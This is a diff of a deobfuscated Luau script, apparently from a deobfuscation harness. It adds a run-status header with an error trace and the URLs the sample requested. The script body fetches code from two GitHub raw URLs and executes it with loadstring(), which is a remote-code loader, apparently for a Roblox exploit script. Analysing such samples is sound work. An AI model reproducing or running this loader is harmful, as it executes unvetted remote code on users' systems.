@@ -1,8 +1,24 @@
+-- run status: script error: LPH:23: LPH:11: [string "Luraph"]:1: Chilli Library bootstrap is invalid.
+--   /home/z/my-project/Charlie-Deobfuscation/samples/v15_0/output/917b1ddbe4c97928.deobf.luau.harness.luau:5501
+--   [string "Luraph"]:1 function fR
+--   [string "Luraph"]:1
+--   [string "Luraph"]:1
+--   Script:3
+--   /home/z/my-project/Charlie-Deobfuscation/samples/v15_0/output/917b1ddbe4c97928.deobf.luau.harness.luau:5506
+--   
+-- 54 statements recorded in 1.38s
+-- URLs requested:
+--   https://raw.githubusercontent.com/tienkhanh1/spicy/refs/heads/main/DiscordLink
+--   https://raw.githubusercontent.com/tienkhanh1/spicy/main/Chilli%20Library
+
+-- loadstring() of 164346 bytes: "return setmetatable({[88]=buffer.readi32,[43]=buffer.readbits,[97]=string.format,[12]=table.move,wk=function(G,y,W,w,_,k,p,l,h,P,m,Q)if P<=303 then if P<=302 then local o,D=h-128,(k-128)*16384;local s"
 local function onAttributeChanged(value)
 	local connection = value.AttributeChanged:Connect(function(attribute)
 	end)
+
 	connection:Disconnect()
 end
+
 onAttributeChanged(game)
 onAttributeChanged(workspace)
 local Folder = Instance.new("Folder")
@@ -19,14 +35,17 @@ local HttpService = game:GetService("HttpService")
 onAttributeChanged(HttpService)
 local RunService = game:GetService("RunService")
 onAttributeChanged(RunService)
+
 local function helper()
 	local response = game:HttpGet("https://raw.githubusercontent.com/tienkhanh1/spicy/refs/heads/main/DiscordLink")
 	loadstring(response)()
 end
+
 task.spawn(function()
 	helper()
 end, function()
 	helper()
 end)
+
 local response3 = game:HttpGet("https://raw.githubusercontent.com/tienkhanh1/spicy/main/Chilli%20Library")
 loadstring(response3)()
